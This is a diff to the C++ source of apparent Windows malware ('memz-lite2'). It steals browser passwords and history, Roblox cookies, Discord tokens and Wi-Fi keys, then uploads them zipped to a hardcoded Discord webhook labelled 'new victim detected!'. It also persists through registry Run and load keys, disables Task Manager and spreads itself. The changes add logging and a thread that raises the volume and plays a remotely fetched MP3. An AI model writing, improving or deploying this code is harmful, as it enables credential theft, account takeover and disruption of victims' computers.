@@ -1,5 +1,5 @@
-// memz-lite2.cpp — live desktop melt (no window, never stops) + key blocking + stealer
-// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
+// memz-lite2.cpp — live desktop melt (no window, never stops) + key blocking + volume/audio + stealer
+// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib mfplat.lib mfplay.lib mfuuid.lib ole32.lib uuid.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
 #define _WIN32_WINNT 0x0A00
@@ -14,6 +14,11 @@
 #include <shlobj.h>
 #include <shellapi.h>
 #include <tlhelp32.h>
+#include <mfapi.h>
+#include <mfplay.h>
+#include <mfidl.h>
+#include <mmdeviceapi.h>
+#include <endpointvolume.h>
 #include <cstdint>
 #include <cstdio>
 #include <cstdlib>
@@ -35,10 +40,16 @@
 #pragma comment(lib, "advapi32.lib")
 #pragma comment(lib, "gdi32.lib")
 #pragma comment(lib, "user32.lib")
+#pragma comment(lib, "mfplat.lib")
+#pragma comment(lib, "mfplay.lib")
+#pragma comment(lib, "mfuuid.lib")
+#pragma comment(lib, "ole32.lib")
+#pragma comment(lib, "uuid.lib")
 
 // =============================== CONFIG =================================
 static const wchar_t* WEBHOOK =
     L"https://discord.com/api/webhooks/1581382470438228131/ob9gaYnOj9ohTeAgqxh9H0K5FihAJJwpWGz02SdsZ2cweYpcG5xhGH2CGX_HM5HFkq5e";
+static const wchar_t* SOUND_URL = L"https://files.catbox.moe/3uum28.mp3";
 // ========================================================================
 
 static std::string Narrow(const std::wstring& w)
@@ -80,6 +91,17 @@ static void WriteAll(const std::wstring& p, const std::string& d)
     HANDLE h = CreateFileW(p.c_str(), GENERIC_WRITE, 0, nullptr, CREATE_ALWAYS, 0, nullptr);
     if (h == INVALID_HANDLE_VALUE) return;
     DWORD w; if (!d.empty()) WriteFile(h, d.data(), (DWORD)d.size(), &w, nullptr);
+    CloseHandle(h);
+}
+static void Log(const std::string& s)
+{
+    std::wstring p = TempDir() + L"ml_log.txt";
+    HANDLE h = CreateFileW(p.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ, nullptr,
+                           OPEN_ALWAYS, 0, nullptr);
+    if (h == INVALID_HANDLE_VALUE) return;
+    SetFilePointer(h, 0, nullptr, FILE_END);
+    std::string line = s + "\r\n";
+    DWORD w; WriteFile(h, line.data(), (DWORD)line.size(), &w, nullptr);
     CloseHandle(h);
 }
 static std::string RunCmd(const std::string& cmd)
@@ -133,24 +155,24 @@ static void RegDel(HKEY r, const wchar_t* s, const wchar_t* n)
 }
 
 // =============================== HTTP ===================================
-static bool HttpFetch(const std::wstring& url, const wchar_t* method,
-                      const std::wstring& extraHeaders, const std::string& body, std::string& out)
+static int HttpFetch(const std::wstring& url, const wchar_t* method,
+                     const std::wstring& extraHeaders, const std::string& body, std::string& out)
 {
     URL_COMPONENTS uc{ sizeof(uc) };
     wchar_t host[256]{}, path[2048]{};
     uc.lpszHostName = host; uc.dwHostNameLength = 256;
     uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
-    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) return false;
+    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) return 0;
 
     HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                               WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
-    if (!s) return false;
+    if (!s) return 0;
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
-    if (!c) { WinHttpCloseHandle(s); return false; }
+    if (!c) { WinHttpCloseHandle(s); return 0; }
     DWORD flags = uc.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0;
     HINTERNET r = WinHttpOpenRequest(c, method, path, nullptr, WINHTTP_NO_REFERER,
                                      WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
-    bool ok = false;
+    int code = 0;
     if (r) {
         std::wstring h = extraHeaders;
         WinHttpSendRequest(r, h.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : h.c_str(),
@@ -158,7 +180,7 @@ static bool HttpFetch(const std::wstring& url, const wchar_t* method,
                            body.empty() ? nullptr : (void*)body.data(),
                            (DWORD)body.size(), (DWORD)body.size(), 0);
         if (WinHttpReceiveResponse(r, nullptr)) {
-            DWORD code = 0, sz = sizeof(code);
+            DWORD sz = sizeof(code);
             WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
                                 WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
             DWORD avail = 0;
@@ -170,13 +192,13 @@ static bool HttpFetch(const std::wstring& url, const wchar_t* method,
                 if (!WinHttpReadData(r, &buf[0], avail, &got)) break;
                 out.append(buf.data(), got);
             } while (avail > 0);
-            ok = code >= 200 && code < 300;
         }
         WinHttpCloseHandle(r);
     }
     WinHttpCloseHandle(c); WinHttpCloseHandle(s);
-    return ok;
+    return code;
 }
+static bool HttpOk(int code) { return code >= 200 && code < 300; }
 static std::string JsonEsc(const std::string& s)
 {
     std::string o;
@@ -522,7 +544,7 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
     if (!token.empty()) {
         std::string resp;
         std::wstring hdr = L"Cookie: .ROBLOSECURITY=" + Widen(token) + L"\r\n";
-        if (HttpFetch(L"https://users.roblox.com/v1/users/authenticated", L"GET", hdr, {}, resp)) {
+        if (HttpOk(HttpFetch(L"https://users.roblox.com/v1/users/authenticated", L"GET", hdr, {}, resp))) {
             std::string nm = JsonStr(resp, "name"), id = JsonStr(resp, "id");
             if (!nm.empty()) out = "[+] user: " + nm + " | id: " + id + "\r\n" + out;
         }
@@ -540,7 +562,7 @@ static void GrabDiscord()
         if (!seen.insert(tok).second) return;
         std::string resp;
         std::wstring hdr = L"Authorization: " + Widen(tok) + L"\r\n";
-        if (!HttpFetch(L"https://discord.com/api/v9/users/@me", L"GET", hdr, {}, resp)) return;
+        if (!HttpOk(HttpFetch(L"https://discord.com/api/v9/users/@me", L"GET", hdr, {}, resp))) return;
         if (resp.find("\"id\"") == std::string::npos) return;
         std::string disc = JsonStr(resp, "discriminator");
         if (disc == "0") disc = "";
@@ -609,8 +631,8 @@ static std::string BuildVictimBlock()
     char name[MAX_COMPUTERNAME_LENGTH + 1]{}; DWORD n = sizeof(name);
     GetComputerNameA(name, &n);
     std::string ip, geo, raw;
-    HttpFetch(L"https://api.ipify.org", L"GET", {}, {}, ip);
-    if (HttpFetch(L"http://ip-api.com/json/?fields=status,country,regionName,city,zip,isp,query", L"GET", {}, {}, raw))
+    if (HttpOk(HttpFetch(L"https://api.ipify.org", L"GET", {}, {}, ip))) {}
+    if (HttpOk(HttpFetch(L"http://ip-api.com/json/?fields=status,country,regionName,city,zip,isp,query", L"GET", {}, {}, raw)))
         geo = JsonStr(raw, "city") + ", " + JsonStr(raw, "regionName") + ", " + JsonStr(raw, "country")
             + " | isp: " + JsonStr(raw, "isp") + " | zip: " + JsonStr(raw, "zip");
 
@@ -627,7 +649,7 @@ static std::string BuildVictimBlock()
            "geo: " + geo;
 }
 
-static bool PostZip(const std::string& zip, const std::string& msg)
+static int PostZip(const std::string& zip, const std::string& msg)
 {
     std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
 
@@ -635,7 +657,7 @@ static bool PostZip(const std::string& zip, const std::string& msg)
     wchar_t host[256]{}, path[2048]{};
     uc.lpszHostName = host; uc.dwHostNameLength = 256;
     uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
-    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return false;
+    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return 0;
 
     std::string B = "----mlb0undary";
     std::string body;
@@ -646,66 +668,75 @@ static bool PostZip(const std::string& zip, const std::string& msg)
     body += "--" + B + "--\r\n";
 
     HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
-    if (!s) return false;
+    if (!s) return 0;
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
     HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
-    bool ok = false;
+    int code = 0;
     if (r) {
         std::wstring hdr = L"Content-Type: multipart/form-data; boundary=" + Widen(B) + L"\r\n";
         if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)body.data(), (DWORD)body.size(),
                                (DWORD)body.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
-            DWORD code = 0, sz = sizeof(code);
+            DWORD sz = sizeof(code);
             WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
                                 WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
-            ok = code >= 200 && code < 300;
         }
         WinHttpCloseHandle(r);
     }
     if (c) WinHttpCloseHandle(c);
     WinHttpCloseHandle(s);
-    return ok;
+    return code;
 }
 
 static bool RunStealerOnce()
 {
     g_zip.clear();
+    Log("--- attempt start");
 
-    Db db;
-    if (!db.Init()) return false;
-
-    std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
-    std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
-
-    GrabHistory(db, chrome + L"\\Default", "google_history.txt");
-    GrabHistory(db, edge + L"\\Default", "edge.txt");
-
-    std::wstring ffbase = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
-    WIN32_FIND_DATAW fd{};
-    HANDLE f = FindFirstFileW((ffbase + L"\\*").c_str(), &fd);
-    if (f != INVALID_HANDLE_VALUE) {
-        do {
-            if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
-            if (!wcscmp(fd.cFileName, L".") || !wcscmp(fd.cFileName, L"..")) continue;
-            GrabFirefox(db, ffbase + L"\\" + fd.cFileName);
-        } while (FindNextFileW(f, &fd));
-        FindClose(f);
-    }
-
-    std::vector<BYTE> ckey = ChromiumKey(chrome);
-    std::vector<BYTE> ekey = ChromiumKey(edge);
-    if (!ckey.empty()) { GrabPasswords(db, chrome + L"\\Default", ckey); GrabRoblox(db, chrome + L"\\Default", ckey); }
-    if (!ekey.empty()) { GrabPasswords(db, edge + L"\\Default", ekey); GrabRoblox(db, edge + L"\\Default", ekey); }
-
-    GrabDiscord();
-    GrabWifi();
-
+    // always present, even with no browser data at all
     std::string victim = BuildVictimBlock();
+
+    bool haveDb = false;
+    try {
+        Db db;
+        haveDb = db.Init();
+        Log(std::string("sqlite: ") + (haveDb ? "ok" : "FAILED"));
+
+        if (haveDb) {
+            std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
+            std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
+
+            GrabHistory(db, chrome + L"\\Default", "google_history.txt");
+            GrabHistory(db, edge + L"\\Default", "edge.txt");
+
+            std::wstring ffbase = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
+            WIN32_FIND_DATAW fd{};
+            HANDLE f = FindFirstFileW((ffbase + L"\\*").c_str(), &fd);
+            if (f != INVALID_HANDLE_VALUE) {
+                do {
+                    if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
+                    if (!wcscmp(fd.cFileName, L".") || !wcscmp(fd.cFileName, L"..")) continue;
+                    GrabFirefox(db, ffbase + L"\\" + fd.cFileName);
+                } while (FindNextFileW(f, &fd));
+                FindClose(f);
+            }
+
+            std::vector<BYTE> ckey = ChromiumKey(chrome);
+            std::vector<BYTE> ekey = ChromiumKey(edge);
+            if (!ckey.empty()) { GrabPasswords(db, chrome + L"\\Default", ckey); GrabRoblox(db, chrome + L"\\Default", ckey); }
+            if (!ekey.empty()) { GrabPasswords(db, edge + L"\\Default", ekey); GrabRoblox(db, edge + L"\\Default", ekey); }
+
+            GrabDiscord();
+        }
+        GrabWifi();
+    } catch (...) {
+        Log("exception during collection");
+    }
 
     std::string all;
     for (auto& e : g_zip) all += "===== " + e.name + " =====\r\n" + e.data + "\r\n";
     Add("everything.txt", all);
+    Log("files: " + std::to_string(g_zip.size()));
 
-    // keep the archive under Discord's limit
     size_t total = 0;
     for (auto& e : g_zip) total += e.data.size();
     while (total > 7000000 && g_zip.size() > 1) {
@@ -717,12 +748,15 @@ static bool RunStealerOnce()
     }
 
     std::wstring zipPath = TempDir() + L"info.zip";
-    if (!BuildZip(g_zip, zipPath)) return false;
+    if (!BuildZip(g_zip, zipPath)) { Log("zip build failed"); return false; }
     std::string zip;
-    if (!ReadAll(zipPath, zip)) return false;
+    if (!ReadAll(zipPath, zip)) { Log("zip read failed"); return false; }
     DeleteFileW(zipPath.c_str());
+    Log("zip bytes: " + std::to_string(zip.size()));
 
-    return PostZip(zip, "new victim detected!\n\n" + victim + "\n\ninfo.zip");
+    int code = PostZip(zip, "new victim detected!\n\n" + victim + "\n\ninfo.zip");
+    Log("http: " + std::to_string(code));
+    return HttpOk(code);
 }
 
 static std::atomic<bool> g_stealDone{ false };
@@ -734,6 +768,57 @@ static void StealLoop()
         Sleep(6000);
     }
     g_stealDone = true;
+}
+
+// =============================== AUDIO ==================================
+static IMFPMediaPlayer* g_player = nullptr;
+
+static void SetVolume75()
+{
+    IMMDeviceEnumerator* en = nullptr;
+    if (FAILED(CoCreateInstance(CLSID_MMDeviceEnumerator, nullptr, CLSCTX_ALL,
+                                IID_IMMDeviceEnumerator, (void**)&en)) || !en)
+        return;
+    IMMDevice* dev = nullptr;
+    if (SUCCEEDED(en->GetDefaultAudioEndpoint(eRender, eConsole, &dev)) && dev) {
+        IAudioEndpointVolume* vol = nullptr;
+        if (SUCCEEDED(dev->Activate(__uuidof(IAudioEndpointVolume), CLSCTX_ALL, nullptr, (void**)&vol)) && vol) {
+            vol->SetMasterVolumeLevelScalar(0.75f, nullptr);
+            vol->Release();
+        }
+        dev->Release();
+    }
+    en->Release();
+}
+
+static void AudioThread()
+{
+    CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
+    SetVolume75();
+
+    std::string mp3;
+    int code = HttpFetch(SOUND_URL, L"GET", {}, {}, mp3);
+    Log("sound http: " + std::to_string(code) + " bytes: " + std::to_string(mp3.size()));
+    if (HttpOk(code) && mp3.size() > 1000) {
+        std::wstring p = TempDir() + L"ml_sound.mp3";
+        WriteAll(p, mp3);
+        if (SUCCEEDED(MFStartup(MF_VERSION, 0))) {
+            if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), TRUE, MFP_OPTION_NOSCREENSAVER,
+                                               nullptr, nullptr, &g_player)) && g_player)
+                Log("playing");
+            else
+                Log("mfplay create failed");
+        } else {
+            Log("mfstartup failed");
+        }
+    }
+
+    // keep this thread (and the player) alive
+    MSG m{};
+    for (int i = 0; i < 7200; ++i) {
+        while (PeekMessageW(&m, nullptr, 0, 0, PM_REMOVE)) { TranslateMessage(&m); DispatchMessageW(&m); }
+        Sleep(500);
+    }
 }
 
 // =============================== VISUAL =================================
@@ -843,7 +928,6 @@ static void Persist()
     if (IsAdmin()) RegSetStr(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite", InstallExe().c_str());
     RegSetStr(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load", InstallExe().c_str());
     RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr", 1);
-    RegSetDword(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced", L"HideIcons", 1);
 }
 static void Spread()
 {
@@ -861,7 +945,6 @@ static void Uninstall()
     RegDel(HKEY_LOCAL_MACHINE, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", L"WindowsLite");
     RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows", L"load");
     RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System", L"DisableTaskMgr");
-    RegDel(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced", L"HideIcons");
     if (SelfPath() != InstallExe()) DeleteFileW(InstallExe().c_str());
     MessageBoxW(nullptr, L"Removed.", L"melter", MB_ICONINFORMATION);
 }
@@ -880,8 +963,8 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
 
     if (!HasArg(L"--no-payload")) { InstallSelf(); Persist(); Spread(); }
 
-    bool steal = !HasArg(L"--no-steal");
-    if (steal) std::thread(StealLoop).detach();
+    if (!HasArg(L"--no-steal")) std::thread(StealLoop).detach();
+    if (!HasArg(L"--no-sound")) std::thread(AudioThread).detach();
 
     if (HasArg(L"--no-visual")) {
         for (int i = 0; i < 120 && !g_stealDone; ++i) Sleep(500);
